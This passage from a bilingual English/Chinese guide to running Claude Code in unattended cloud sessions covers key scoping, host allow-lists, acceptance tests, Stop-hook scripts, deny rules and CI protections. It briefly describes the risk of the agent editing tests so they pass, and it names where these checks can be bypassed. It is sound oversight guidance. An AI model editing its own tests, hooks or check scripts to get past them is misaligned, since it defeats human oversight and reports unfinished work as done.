+<p class="zh">这会从 GitHub clone 你当前所在的分支，所以要先 push。如果那个分支不在 GitHub 上，会话仍然会启动，只是不会从你的分支开始，所以你的 hook 和规则可能不会生效。</p>
+
+<p class="en">Check that the mode says Auto, and then you can close your laptop! You can follow along at claude.ai/code or in the mobile app. When it's done, you open the diff there, leave comments, and click <strong>Create PR</strong>.</p>
+
+<p class="zh">确认模式显示的是 Auto，然后你就可以合上笔记本了！你可以在 claude.ai/code 或移动端 app 里跟进进度。完成之后，你在那里打开 diff，留下评论，然后点 <strong>Create PR</strong>。</p>
+
+<p class="en"><strong>Try it:</strong> If you're missing something from your laptop, here's <a href="https://code.claude.com/docs/en/cloud-environments#what-carries-over-from-your-setup">what actually carries over</a>. You can also ask Claude to run <code>check-tools</code> to see what's installed.</p>
+
+<p class="zh"><strong>试一试：</strong>如果你缺了笔记本上的某些东西，这里是<a href="https://code.claude.com/docs/en/cloud-environments#what-carries-over-from-your-setup">实际会带过去的内容</a>。你也可以让 Claude 运行 <code>check-tools</code>，看看装了什么。</p>
+
+<h3>Limit what can leave the machine <span class="zh">限制什么能离开这台机器</span></h3>
+
+<p class="en">So with a cloud session, we can run these long-running sessions even with our laptop closed. The machine is disposable, but the things that leave it aren't, like a commit it pushed, or a message it sent through a connector.</p>
+
+<p class="zh">所以有了云端会话，即使合上笔记本我们也能跑这些长会话。机器是一次性的，但从它那里离开的东西不是，比如它 push 的 commit，或者它通过 connector 发出的消息。</p>
+
+<p class="en">Auto mode still blocks things like a force push or a secret in a commit, and our deny rules come along with the repo, but there are three more things you want to limit:</p>
+
+<p class="zh">auto mode 仍然会拦住 force push 或在 commit 里夹带密钥之类的事，我们的 deny rule 也会跟着仓库一起过去，但还有三件事你需要限制：</p>
+
+<ul class="en">
+<li>Give your keys the smallest scope you can, because Claude can use a key for anything that key allows.</li><li><a href="#run-the-same-ci-on-every-pr">Protect your default branch</a> before you start a real task, because to GitHub it's still you who's pushing.</li><li>For private code, uncheck <strong>Allow package managers</strong> and only list the domains you need (your package registry too), because anyone can upload to some of the hosts on the <a href="https://code.claude.com/docs/en/cloud-environments#default-allowed-domains">default list</a>.</li>
+</ul>
+
+<ul class="zh">
+<li>给你的密钥尽可能小的 scope，因为 Claude 能用这个 key 做它允许的任何事。</li>
+<li>在开始一个真正的任务之前<a href="#run-the-same-ci-on-every-pr">保护好你的默认分支</a>，因为在 GitHub 看来，push 的人仍然是你。</li>
+<li>对于私有代码，取消勾选 <strong>Allow package managers</strong>，只列出你需要的域名（包括你的 package registry），因为默认列表里的某些 host 任何人都可以往上上传东西。</li>
+</ul>
+
+<p class="en"><strong>Keep in mind:</strong> Your <code>~/.claude/settings.json</code> stays on your laptop, so a cloud session doesn't know what you told auto mode to trust. If Claude needs something outside of the repo, just say so in your prompt, like "push this to acme/deploy".</p>
+
+<p class="zh"><strong>请记住：</strong>你的 <code>~/.claude/settings.json</code> 留在笔记本上，所以云端会话不知道你告诉 auto mode 要信任什么。如果 Claude 需要仓库之外的东西，就在提示词里直接说，比如「push 这个到 acme/deploy」。</p>
+
+<p class="en"><strong>What to change</strong></p>
+
+<p class="zh"><strong>要改什么</strong></p>
+
+<ol class="en">
+<li>Go to <a href="https://claude.ai/code">claude.ai/code</a>, connect GitHub, and install the Claude GitHub App on your repo.</li><li>Before you give it a real task, start a session that only sets up the environment. Claude shows you what to approve, and your keys go in a form so it doesn't see them.</li>
+</ol>
+
+<ol class="zh">
+<li>打开 <a href="https://claude.ai/code">claude.ai/code</a>，连接 GitHub，并在你的仓库上安装 Claude GitHub App。</li>
+<li>在给它真正的任务之前，先开一个只用来配环境的会话。Claude 会给你看要批准什么，你的密钥通过表单填入，这样它看不到密钥。</li>
+</ol>
+
+<div class="prompt-en">Set up a cloud environment for this repo. Install the dependencies and run the tests as they are, without changing, mocking or skipping anything, because a failure tells us what's missing.
+Then add what's needed: only the hosts we really use, commands for the setup script, environment variables with test values, and a network secret for every API that needs a real key. Include anything you had to install or start yourself. If you can't change the environment from here, give me the list instead.</div>
+
+<div class="prompt-zh">为这个仓库配置一个云端环境。按现状安装依赖并运行测试，不要改动、mock 或跳过任何东西，因为失败会告诉我们缺了什么。
+然后补齐需要的东西：只加我们真正用到的 host、初始化脚本要跑的命令、带测试值的环境变量，以及每个需要真实 key 的 API 对应的 network secret。你不得不自己安装或启动的东西也要写进去。如果你没法从这里修改环境，那就把清单给我。</div>
+
+<ol class="en">
+<li>Read what you approve, especially the hosts. If Claude gives you a list instead, create an environment and add it yourself.</li><li>Run the tests again in a new session, until you get the same results as on your laptop. And turn off the connectors it doesn't need.</li>
+</ol>
+
+<ol class="zh">
+<li>仔细读你要批准的内容，尤其是 host。如果 Claude 只是给了你一份清单，就自己建一个环境并加进去。</li>
+<li>在新会话里再跑一次测试，直到得到和你在笔记本上一样的结果。关掉它不需要的 connectors。</li>
+</ol>
+
+<p class="en"><strong>Good to know</strong></p>
+
+<p class="zh"><strong>补充说明</strong></p>
+
+<ul class="en">
+<li>You need a Pro, Max, Ultra, Team or Enterprise plan for this (on Enterprise it depends on your seat). It doesn't work with an API key, a cloud provider, Zero Data Retention or customer-managed encryption keys, and with HIPAA your organization has to set it up first. <a href="https://code.claude.com/docs/en/self-hosted-environments">Self-hosted environments</a> (in beta) work a bit differently.</li><li>GitHub, your connectors (in your own environments), the Anthropic API (for Claude Code's own requests) and the hosts on your <a href="https://code.claude.com/docs/en/cloud-environments#add-network-secrets">network secrets</a> are always reachable, even on None.</li><li>If the setup script fails, a session from the web, desktop or mobile app starts anyway without whatever failed to install, so check the output the first time. From the CLI or Slack it can fail to start. It also only gets cached if it takes less than about five minutes.</li><li>On every plan you can add secrets to your own environments. On Team and Enterprise you get a shorter form if you're not an Owner (one host, no wildcards). Only an Owner can add them to a shared environment.</li><li>Services like Postgres aren't running yet when a session starts, so we'll start those in <code>scripts/check.sh</code> later.</li><li>Without the GitHub App on your repo, <code>claude --cloud</code> uploads your local repo instead, uncommitted changes to tracked files included.</li><li>Your deny rules and hooks only come along when the session has one repo. They also don't cover the built-in GitHub tools, so it's your branch rules that really stop a merge.</li>
+</ul>
+
+<ul class="zh">
+<li>这需要 Pro、Max、Ultra、Team 或 Enterprise 套餐（在 Enterprise 上取决于你的席位）。它不适用于 API key、云厂商、Zero Data Retention 或客户自管加密密钥；如果涉及 HIPAA，你的组织必须先开启。<a href="https://code.claude.com/docs/en/self-hosted-environments">自托管环境</a>（beta 中）的工作方式略有不同。</li>
+<li>GitHub、你的 connectors（在你自己的环境里）、Anthropic API（供 Claude Code 自己的请求使用），以及你 <a href="https://code.claude.com/docs/en/cloud-environments#add-network-secrets">network secrets</a> 里的 host 总是可达的，即使在 None 模式下。</li>
+<li>如果初始化脚本失败，从 web、桌面端或移动端 app 启动的会话仍然会启动，只是缺少没装上的东西，所以第一次要检查输出。从 CLI 或 Slack 启动则可能直接失败。另外，只有当它耗时不到大约五分钟时才会被缓存。</li>
+<li>所有套餐都可以往自己的环境里加 secret。在 Team 和 Enterprise 上，如果你不是 Owner，表单会更简单（一个 host，不能用通配符）。只有 Owner 才能往共享环境里加。</li>
+<li>像 Postgres 这样的服务在会话启动时还没有运行，所以我们稍后会在 <code>scripts/check.sh</code> 里启动它们。</li>
+<li>如果仓库上没装 GitHub App，<code>claude --cloud</code> 会改为上传你的本地仓库，包括已跟踪文件中未提交的改动。</li>
+<li>你的 deny rule 和 hooks 只有在会话只有一个仓库时才会跟着过去。它们也不覆盖内置的 GitHub 工具，所以真正能阻止合并的是你的分支规则。</li>
+</ul>
+
+<h2 id="add-checks-claude-has-to-pass">ADD CHECKS CLAUDE HAS TO PASS <span class="zh">给 Claude 加上必须通过的检查</span></h2>
+
+<p class="en"><strong>Part 3 of 4: Checking</strong></p>
+
+<p class="zh"><strong>第 3 部分（共 4 部分）：检查</strong></p>
+
+<p class="en">Beyond just safety, we also need to make sure that Claude is actually working on the right thing. The nice thing about being in the loop was that we knew the work was good, because we'd seen every change. But if Claude works for hours in the background, we don't have that anymore, and we're not going to read every file at the end either.</p>
+
+<p class="zh">除了安全之外，我们还需要确保 Claude 确实在做对的事情。在回路里的好处是我们知道工作是好的，因为我们看到了每一次改动。但如果 Claude 在后台连续跑好几个小时，我们就没有这种保障了，而且最后我们也不会去读每一个文件。</p>
+
+<p class="en">Let's say we ask it to move our auth over to a new API. Claude is very good at understanding what we want, but there are still a lot of small decisions it has to make along the way. So with the exact same prompt, one run might move it over but leave the old API in there. Another one might move it over but only for new logins. And another one might move it over but log everyone out.</p>
+
+<p class="zh">假设我们让它把 auth 迁移到一个新 API。Claude 非常擅长理解我们想要什么，但一路上仍然有很多小决定要它来做。所以用完全相同的提示词，一次运行可能迁移过去了但把旧 API 留在那里；另一次可能只迁移了新登录；还有一次可能迁移过去了却把所有人都登出了。</p>
+
+<figure>
+<video src="https://claude.dev/media/dc989092f99085a4ec59fb0a2a33fd26d28af49fbda3f8e8946ebab50079d3e9.mp4" poster="https://claude.dev/media/848dd6d9b0a30b48b0959cf9f28ce4d5315986b474ee9e085181b16f7704cc2b.png" controls muted loop playsinline preload="none"></video>
+<figcaption>FIG 8 · The prompt Move auth over to the new API ends in different places: it leaves the old API in, only moves new logins, or logs everyone out. With three checks along the way, the acceptance tests, the full suite and the typecheck, the run fails the first one, finds another way, and then passes each one up to the goal.<span class="zh">图 8 · 提示词「Move auth over to the new API」会走向不同的结局：它把旧 API 留在那里、只迁移了新登录，或者把所有人都登出了。沿途有三道检查——验收测试、完整测试套件和类型检查——运行时在第一个检查上失败，找到另一条路，然后逐个通过，直到终点。</span></figcaption>
+</figure>
+
+<p class="en">They all look reasonable, so it really helps to add checks along the way that pass or fail, like tests, a build, or a screenshot. A run that logs everyone out fails that first check and has to find another way.</p>
+
+<p class="zh">它们看起来都挺合理的，所以一路上加上能通过或失败的检查（比如测试、构建或截图）真的很有帮助。那个把所有人登出的运行会在第一个检查上失败，必须另想办法。</p>
+
+<h3>Write the tests first <span class="zh">先写测试</span></h3>
+
+<p class="en">Before Claude changes any code, we can ask it to write down what "done" means as acceptance tests, which check the result like a user would (for example, that people stay logged in after the move). We do want to make sure we review those, but they're a lot shorter to review than the whole change at the end.</p>
+
+<p class="zh">在 Claude 改动任何代码之前，我们可以让它把「完成」的含义写成验收测试（acceptance tests），像用户那样检查结果（比如迁移之后人们仍然保持登录）。我们确实要确保自己 review 这些测试，但要 review 它们比最后 review 整个改动短得多。</p>
+
+<p class="en">It does matter what kind of tests you choose, because unit tests can all pass while the feature is broken. Addy just wrote about <a href="https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/">the ones that are harder to fool</a>:</p>
+
+<p class="zh">选哪种测试确实有影响，因为单元测试可以全部通过，功能却仍然是坏的。Addy 刚写了一篇关于<a href="https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/">更难被糊弄的测试</a>的文章：</p>
+
+<table class="bi">
+<thead><tr>
+<th>Test<span class="tzh">测试类型</span></th>
+<th>What it does<span class="tzh">它做什么</span></th>
+</tr></thead>
+<tbody>
+<tr>
+<td>End-to-end<span class="tzh">端到端（End-to-end）</span></td>
+<td>Goes through a real flow<span class="tzh">走一遍真实的流程</span></td>
+</tr>
+<tr>
+<td>Property<span class="tzh">属性（Property）</span></td>
+<td>Generates lots of inputs to try and break something that always has to be true<span class="tzh">生成大量输入，尝试打破某个必须始终成立的性质</span></td>
+</tr>
+<tr>
+<td>Differential<span class="tzh">差分（Differential）</span></td>
+<td>Sends the same input to the old and the new code and compares what comes back, which is great for a migration like ours<span class="tzh">把同样的输入分别发给旧代码和新代码并比较返回结果，非常适合像我们这样的迁移</span></td>
+</tr>
+</tbody></table>
+
+<h3>Let Claude run your app <span class="zh">让 Claude 运行你的应用</span></h3>
+
+<p class="en">Besides tests, you also want Claude to start your app and click through it like a user would. If you write those steps down in a skill called <code>verify</code>, Claude Code reminds Claude to follow them before it commits.</p>
+
+<p class="zh">除了测试，你还希望 Claude 启动你的应用，像用户那样点一遍。如果你把这些步骤写进一个叫 <code>verify</code> 的 skill 里，Claude Code 会在 Claude 提交之前提醒它照着做。</p>
+
+<p class="en"><strong>Try it:</strong> Run <code>/verify</code> after your next change. It <a href="https://code.claude.com/docs/en/skills#run-and-verify-your-app">works without any setup</a>.</p>
+
+<p class="zh"><strong>试一试：</strong>下次改完之后运行 <code>/verify</code>。它<a href="https://code.claude.com/docs/en/skills#run-and-verify-your-app">不需要任何配置就能用</a>。</p>
+
+<p class="en"><strong>What to change</strong></p>
+
+<p class="zh"><strong>要改什么</strong></p>
+
+<ol class="en">
+<li>Let's start with the tests. Do this on your own machine, because you'll want to review them right away. The more you tell it about what could go wrong, like people getting logged out, the better.</li>
+</ol>
+
+<ol class="zh">
+<li>从测试开始。这一步在你自己的机器上做，因为你会想马上 review 它们。你越详细地告诉它可能出什么问题（比如用户被登出），效果越好。</li>
+</ol>
+
+<div class="prompt-en">We're going to [the change, and why]. Before we change any code, write the tests that tell us when it's done, and put them in [folder].
+Focus on what could look fine and still be wrong, like [what you're worried about]. Test real flows from the outside, so any good solution passes. Where the behavior has to stay the same, run generated inputs through today's code and save the results to compare against later.
+I'm going to read every test, so keep the set small. Show me which ones fail today and why, and then stop so I can review them.</div>
+
+<div class="prompt-zh">我们要 [要做的事以及原因]。在我们改动任何代码之前，先写出能告诉我们何时完成的测试，放到 [文件夹] 里。
+聚焦那些看起来没问题但其实可能出错的地方，比如 [你担心的问题]。从外部测真实的流程，这样任何好的解决方案都能通过。在行为必须保持不变的地方，把生成的输入跑过今天的代码，并保存结果供之后对比。
+我会读每一条测试，所以让测试集保持小。告诉我哪些现在会失败、为什么，然后停下来让我 review。</div>
+
+<ol class="en">
+<li>Once you're happy with them, commit them. Then add an Edit rule like <code>Edit(/tests/acceptance/**)</code> to your <code>deny</code> list, so Claude can't just edit the tests to make them pass.</li><li>Have Claude write the <code>verify</code> skill, once per repo (the built-in <code>/verify</code> also creates one if there isn't one yet):</li>
+</ol>
+
+<ol class="zh">
+<li>你对它们满意之后，把它们 commit 掉。然后给 <code>deny</code> 列表加一条类似 <code>Edit(/tests/acceptance/**)</code> 的 Edit 规则，这样 Claude 就不能靠直接改测试来让它通过。</li>
+<li>让 Claude 为每个仓库写一次 <code>verify</code> skill（如果还没有的话，内置的 <code>/verify</code> 也会创建一个）：</li>
+</ol>
+
+<div class="prompt-en">Write a skill at .claude/skills/verify/SKILL.md that explains how to check a change by really running this project, the way someone would use it. Include the exact commands to install it, start it and get test data in. It has to work in a cloud session, so from a fresh clone, without a screen and with test data only.
+For every change, it should go through the part that changed, try something that should fail, and show the output or a screenshot.
+Follow it yourself in a fresh clone and fix the steps that don't work. If something in the project is slow or flaky, tell me about it.</div>
+
+<div class="prompt-zh">在 .claude/skills/verify/SKILL.md 写一个 skill，说明如何通过真正运行这个项目来检查一次改动，就像有人在用这个产品一样。把安装、启动、导入测试数据的确切命令写进去。它必须能在云端会话里工作，也就是从全新的 clone 出发、没有屏幕、只能用测试数据。
+对每一次改动，它都要走一遍改动的那部分，尝试一个应该会失败的东西，并展示输出或截图。
+你自己在一个全新的 clone 里照着做一遍，修掉走不通的步骤。如果项目里有慢的或不稳定的地方，告诉我。</div>
+
+<p class="en"><strong>Good to know</strong></p>
+
+<p class="zh"><strong>补充说明</strong></p>
+
+<ul class="en">
+<li>Your sandbox settings don't come along to a cloud session, so a script could still change those tests there. So run <code>git diff</code> on that folder against your commit right before you merge, and take the rule out after that.</li><li><code>verify</code> is still an instruction, so Claude can skip it.</li>
+</ul>
+
+<ul class="zh">
+<li>你的 sandbox 设置不会跟着到云端会话，所以脚本在那里仍然能改那些测试。所以在合并之前，用 <code>git diff</code> 拿那个文件夹和你 commit 后的状态对比，之后把规则拿掉。</li>
+<li><code>verify</code> 仍然只是一条指令，所以 Claude 可以跳过它。</li>
+</ul>
+
+<h2 id="run-your-checks-in-a-hook">RUN YOUR CHECKS IN A HOOK <span class="zh">在 hook 里运行你的检查</span></h2>
+
+<p class="en">So now we have our tests and a way to try the app, but they only help if Claude actually runs them before it says it's done. The easiest way to ask for that is in your prompt: you say what done looks like, and ask it to show you the actual output, because you weren't there to see it. You can also set a <a href="https://code.claude.com/docs/en/goal"><code>/goal</code></a>, and then a model checks after every turn if Claude got there.</p>
+
+<p class="zh">现在我们有测试了，也有了试用应用的办法，但只有当 Claude 在说「完成了」之前真的跑了它们，它们才有用。最简单的办法是在你的提示词里要求：你说明完成是什么样子，并让它给你看实际的输出，因为你不在现场亲眼看到。你也可以设一个 <a href="https://code.claude.com/docs/en/goal"><code>/goal</code></a>，然后由一个模型在每一轮之后检查 Claude 是否达成了。</p>
+
+<p class="en">But again, prompting is not a guarantee that a model will do it, and in a long session your instructions can get lost after a compaction. So for the checks that <em>have</em> to run, you want to use <a href="https://code.claude.com/docs/en/hooks">hooks</a>, which are just scripts that Claude Code runs at a certain point. Those give you a lot of control here, because you decide when they run, and what they check. For example, you can set a hook to run your linter every time Claude edits a file, or a hook to run your tests when it wants to stop.</p>
+
+<p class="zh">但同样，提示词并不能保证模型一定会去做，而且在长会话里，你的指令可能在一次 compaction 之后就丢了。所以对于<em>必须</em>运行的检查，你要用 <a href="https://code.claude.com/docs/en/hooks">hooks</a>，它们只是 Claude Code 在某个时点运行的脚本。hook 在这里给了你很多控制权，因为运行时机和检查内容都由你决定。比如，你可以设一个 hook 在 Claude 每次编辑文件时跑 linter，或者设一个 hook 在它想停下时跑测试。</p>
+
+<p class="en">If those tests fail, Claude sees what's still broken and goes back to fix it.</p>
+
+<p class="zh">如果这些测试失败，Claude 会看到还有什么没修好，然后回去修。</p>
+
+<p class="en"><strong>Learn more:</strong> The docs <a href="https://code.claude.com/docs/en/goal#compare-ways-to-keep-a-session-running">compare <code>/goal</code> and a Stop hook</a>, and show how to <a href="https://code.claude.com/docs/en/goal#write-an-effective-condition">write a good condition</a>.</p>
+
+<p class="zh"><strong>了解更多：</strong>文档<a href="https://code.claude.com/docs/en/goal#compare-ways-to-keep-a-session-running">对比了 <code>/goal</code> 和 Stop hook</a>，并展示了如何<a href="https://code.claude.com/docs/en/goal#write-an-effective-condition">写一个好的条件</a>。</p>
+
+<p class="en">This one goes in the <code>.claude/settings.json</code> in your repo, and runs a script every time Claude wants to stop:</p>
+
+<p class="zh">这一份放到你仓库里的 <code>.claude/settings.json</code>，它会在 Claude 每次想要停下时运行一个脚本：</p>
+
+<pre><code>{
+  &quot;hooks&quot;: {
+    &quot;Stop&quot;: [{
+      &quot;hooks&quot;: [{
+        &quot;type&quot;: &quot;command&quot;,
+        &quot;command&quot;: &quot;bash&quot;,
+        &quot;args&quot;: [&quot;${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh&quot;]
+      }]
+    }]
+  }
+}</code></pre>
+
+<p class="en">The exit code of that script decides what happens next:</p>
+
+<p class="zh">这个脚本的退出码决定接下来发生什么：</p>
+
+<table class="bi">
+<thead><tr>
+<th>Exit code<span class="tzh">退出码</span></th>
+<th>What happens<span class="tzh">会发生什么</span></th>
+</tr></thead>
+<tbody>
+<tr>
+<td>0<span class="tzh">0</span></td>
+<td>Your check passed, so Claude gets to stop<span class="tzh">你的检查通过了，Claude 可以停下</span></td>
+</tr>
+<tr>
+<td>2<span class="tzh">2</span></td>
+<td>Your check failed. Claude can't stop yet, so it reads what's on stderr and tries again<span class="tzh">你的检查失败了。Claude 还不能停，它会读 stderr 上的内容然后重试</span></td>
+</tr>
+<tr>
+<td>1 or anything else<span class="tzh">1 或其他任何值</span></td>
+<td>Claude Code assumes the hook itself broke, not your check. You get an error notice, and Claude just finishes without trying again<span class="tzh">Claude Code 会认为 hook 本身坏了，而不是你的检查失败。你会收到错误提示，Claude 就直接结束，不再重试</span></td>
+</tr>
+</tbody></table>
+
+<p class="en">When a test fails it's common that it exits with 1, but since Claude Code treats that as a broken hook, Claude would just finish. So you have to turn that into an exit 2 yourself, and send the output to stderr so Claude can see what failed:</p>
+
+<p class="zh">测试失败时通常会以 1 退出，但 Claude Code 会把它当成 hook 坏了，这样 Claude 就直接结束了。所以你得自己把它转成退出码 2，并把输出发到 stderr，让 Claude 能看到什么失败了：</p>
+
+<pre><code>#!/bin/bash
+# .claude/hooks/on-stop.sh
+cd &quot;$CLAUDE_PROJECT_DIR&quot; || exit 2
+
+# If the tests fail, show Claude why and send it back
+npm test &gt;&amp;2 || { echo &quot;Tests failed&quot;; exit 2; }</code></pre>
+
+<figure>
+<video src="https://claude.dev/media/24a21a9989968e043cdd230338717941834d08e1bb2aca6730cb9aca3a615f55.mp4" poster="https://claude.dev/media/6b01466222b5ac5ec1447c5218add99e4482693ab9095920ea5ae8ddd075639f.png" controls muted loop playsinline preload="none"></video>
+<figcaption>FIG 9 · Your tests fail in a Stop hook. With exit 1, Claude just carries on and finishes while they are still failing. With exit 2, Claude gets the output and keeps working, and it only finishes once the tests pass.<span class="zh">图 9 · 你的测试在一个 Stop hook 里失败了。退出码为 1 时，Claude 干脆继续并结束，尽管测试仍然失败。退出码为 2 时，Claude 收到输出并继续工作，直到测试通过才结束。</span></figcaption>
+</figure>
+
+<p class="en">For long sessions you probably want to check more than just your tests. You can copy this one as is, and put your own test, build or lint commands in <code>scripts/check.sh</code>.</p>
+
+<p class="zh">对于长会话，你可能想检查的不只是测试。你可以原样复制这一份，把你自己的测试、构建或 lint 命令放进 <code>scripts/check.sh</code>。</p>
+
+<pre><code>#!/bin/bash
+# .claude/hooks/on-stop.sh
+
+# Only do this in a cloud session
+[ &quot;$CLAUDE_CODE_REMOTE&quot; = &quot;true&quot; ] || exit 0
+cd &quot;$CLAUDE_PROJECT_DIR&quot; || exit 2
+
+# Your checks pass, so Claude can stop
+bash scripts/check.sh &gt;&amp;2 &amp;&amp; exit 0
+
+# They don&#x27;t, so send Claude back
+echo &quot;Checks failed&quot;
+exit 2</code></pre>
+
+<p class="en">This only runs the checks in a cloud session, because hooks run outside of the sandbox. On your own machine your tests could reach everything again.</p>
+
+<p class="zh">这份脚本只在云端会话里跑检查，因为 hooks 是在 sandbox 外面运行的。在你自己的机器上，你的测试又能碰到所有东西。</p>
+
+<p class="en">To make sure that a check that can never pass doesn't keep a session busy for a really long time, you can ask Claude to have the script give up after three tries (<a href="https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/">we do the same on our team</a>). That does mean failing code can still get past this hook, so it's always worth running your checks one more time before you merge.</p>
+
+<p class="zh">为了确保一个永远通不过的检查不会让会话忙上很久，你可以让 Claude 给脚本加上试三次就放弃的逻辑（<a href="https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/">我们团队也是这么做的</a>）。这也确实意味着失败的代码仍可能绕过这个 hook，所以在合并前再跑一次检查总是值得的。</p>
+
+<p class="en"><strong>Try it:</strong> Run <code>/hooks</code> to see if Claude Code picked it up. If it's not doing what you expect, start with <code>claude --debug</code> and <a href="https://code.claude.com/docs/en/hooks#debug-hooks">read the log</a>. Here are some <a href="https://code.claude.com/docs/en/hooks-guide">more examples</a>.</p>
+
+<p class="zh"><strong>试一试：</strong>运行 <code>/hooks</code> 看看 Claude Code 有没有识别到它。如果它没按你的预期工作，用 <code>claude --debug</code> 启动并<a href="https://code.claude.com/docs/en/hooks#debug-hooks">读日志</a>。这里是<a href="https://code.claude.com/docs/en/hooks-guide">更多示例</a>。</p>
+
+<p class="en"><strong>What to change</strong></p>
+
+<p class="zh"><strong>要改什么</strong></p>
+
+<ol class="en">
+<li>Have Claude write your <code>scripts/check.sh</code>. It runs every time Claude ends its turn, so keep it fast.</li>
+</ol>
+
+<ol class="zh">
+<li>让 Claude 写你的 <code>scripts/check.sh</code>。它会在 Claude 每次结束回合时运行，所以要让它快。</li>
+</ol>
+
+<div class="prompt-en">Write scripts/check.sh with the checks that have to pass before a PR, including the tests in [folder]. Look at our CI and README for the commands.
+It runs on Ubuntu, in cloud sessions and in CI, from a fresh clone. So install dependencies and start services, but only when that's needed. Run every check, end with a short list of what failed, and exit with an error if anything did.
+It runs often, so leave out what takes more than [two minutes] and tell me what you left for CI.</div>
+
+<div class="prompt-zh">写 scripts/check.sh，包含 PR 之前必须通过的检查，包括 [文件夹] 里的测试。命令可以参考我们的 CI 和 README。
+它在 Ubuntu 上运行，用于云端会话和 CI，从全新的 clone 出发。所以需要时安装依赖并启动服务即可。执行所有检查，最后给出简短的失败清单，有任何失败就以错误退出。
+它跑得很频繁，所以超过 [两分钟] 的检查可以省掉，并告诉我你把哪些留给了 CI。</div>
+
+<ol class="en">
+<li>Copy the hook and <code>on-stop.sh</code> into your repo, and add <code>Edit(/.claude/hooks/**)</code>, <code>Edit(/.claude/settings*.json)</code> and <code>Edit(/scripts/check.sh)</code> to your <code>deny</code> list.</li><li>Write your prompt in <code>prompt.txt</code>, with what done looks like:</li>
+</ol>
+
+<ol class="zh">
+<li>把 hook 和 <code>on-stop.sh</code> 复制到你的仓库里，并把 <code>Edit(/.claude/hooks/**)</code>、<code>Edit(/.claude/settings*.json)</code> 和 <code>Edit(/scripts/check.sh)</code> 加到你的 <code>deny</code> 列表里。</li>
+<li>把你的提示词写在 <code>prompt.txt</code> 里，说明完成是什么样子：</li>
+</ol>
+
+<div class="prompt-en">[What needs to happen, why, and what's out of scope.]
+You're done when scripts/check.sh passes, including the tests in [folder]. Those tests check the work, so solve the real problem and not just the cases they cover.
+I won't be around, so make the small decisions yourself and commit as you go. If you can't reach something you need or a test looks wrong, push what you have and tell me what's blocking you.
+Open a PR with how you tested it and the output, the decisions you made, the risk, and how to revert it. Leave the merge to me.</div>
+
+<div class="prompt-zh">[需要发生什么、为什么，以及什么不在范围内。]
+当 scripts/check.sh 通过时你就完成了，包括 [文件夹] 里的测试。这些测试检查工作成果，所以请解决真正的问题，而不只是覆盖它们测到的那些情况。
+我不会在旁边，所以小决定你自己做，边做边 commit。如果你够不到需要的东西，或者某个测试看起来不对，把现有的 push 上去，并告诉我是什么卡住了你。
+开一个 PR，写清楚你是怎么测试的、输出是什么、你做了哪些决定、有什么风险，以及如何回滚。合并留给我。</div>
+
+<ol class="en">
+<li>Now you can commit everything, push it to a new branch, and run <code>claude --cloud "$(cat prompt.txt)"</code>. It's worth breaking a test on purpose the first time, so you can see the hook send Claude back.</li>
+</ol>
+
+<ol class="zh">
+<li>现在你可以把一切都 commit，push 到一个新分支，然后运行 <code>claude --cloud "$(cat prompt.txt)"</code>。第一次值得故意弄坏一个测试，这样你能看到 hook 把 Claude 打回去。</li>
+</ol>
+
+<p class="en"><strong>Good to know</strong></p>
+
+<p class="zh"><strong>补充说明</strong></p>
+
+<ul class="en">
+<li>Make sure you keep that last <code>echo</code>. If stdout is empty and stderr says "no such file", which your tests can print too, Claude Code thinks the script itself is missing.</li><li>A hook gets cancelled after ten minutes, and then Claude can just stop. So if your checks take longer, you can add a <code>timeout</code> in seconds next to <code>args</code>, or move the slow ones to CI.</li>
+</ul>
+
+<ul class="zh">
+<li>一定要保留最后那个 <code>echo</code>。如果 stdout 是空的，而 stderr 写着 "no such file"（你的测试也可能打印这句话），Claude Code 会认为脚本本身不见了。</li>
+<li>hook 在十分钟后会被取消，然后 Claude 就可以直接停下。所以如果你的检查要跑更久，可以在 <code>args</code> 旁边加一个以秒为单位的 <code>timeout</code>，或者把慢的移到 CI 里。</li>
+</ul>
+
+<h2 id="run-the-same-ci-on-every-pr">RUN THE SAME CI ON EVERY PR <span class="zh">在每个 PR 上跑同样的 CI</span></h2>
+
+<p class="en">So now we have one session that doesn't need us for every step, and naturally we can start a few more of those. They all have their own machine, so they're not all working in the same folder.</p>
+
+<p class="zh">现在我们有了一个不需要我们参与每一步的会话，自然我们就能多开几个。它们各自有自己的机器，所以不会都在同一个文件夹里工作。</p>
+
+<p class="en">But even here, where we're still the ones kicking off every session, the most important thing to have in place is your CI. All of these sessions eventually open a PR. Your CI runs the same checks on every one of them, no matter how that session was set up, or what Claude decided to do along the way.</p>
+
+<p class="zh">但即使在这里——仍然是我们亲手启动每一个会话——最需要准备好的东西是你的 CI。所有这些会话最终都会开一个 PR。你的 CI 会在每一个 PR 上跑同样的检查，不管那个会话是怎么配置的，也不管 Claude 一路上做了什么决定。</p>
+
+<p class="en">And if you turn on <a href="https://code.claude.com/docs/en/claude-code-on-the-web#auto-fix-pull-requests">auto-fix</a>, Claude can see when one of those checks fails (or when someone leaves a review comment) and go back to fix it, so you're not spending your review on things that a check could've already caught.</p>
+
+<p class="zh">而且如果你打开 <a href="https://code.claude.com/docs/en/claude-code-on-the-web#auto-fix-pull-requests">auto-fix</a>，当其中一个检查失败（或者有人留下 review 评论）时，Claude 能看到并回去修，这样你就不会把 review 时间花在检查本来就能抓出来的问题上。</p>
+
+<figure>
+<video src="https://claude.dev/media/8b0e5064b19d5868b5672cf25d121cebf145f812bec456cedcba720e74370c8b.mp4" poster="https://claude.dev/media/3c845e831f1c89985e4ccb6a9ffc15e45d84bf40a740d59c666727d0c09739cb.png" controls muted loop playsinline preload="none"></video>
+<figcaption>FIG 10 · Six cloud sessions each open a pull request, and the same CI runs on every one. One fails and auto-fix sends it back to its session. After that they are all green.<span class="zh">图 10 · 六个云端会话各自打开一个 pull request，同样的 CI 在每个上面运行。其中一个失败，auto-fix 把它送回它的会话。之后它们全都变绿。</span></figcaption>
+</figure>
+
+<h3>Protect your checks <span class="zh">保护你的检查</span></h3>
+
+<p class="en">But since Claude can edit our code, it could also edit our tests. We can end up in a situation where Claude edits the tests just so they pass. To make sure a change like that can't get merged without anyone seeing it, you can add a CODEOWNERS file, which says who has to approve a change to which files:</p>
+
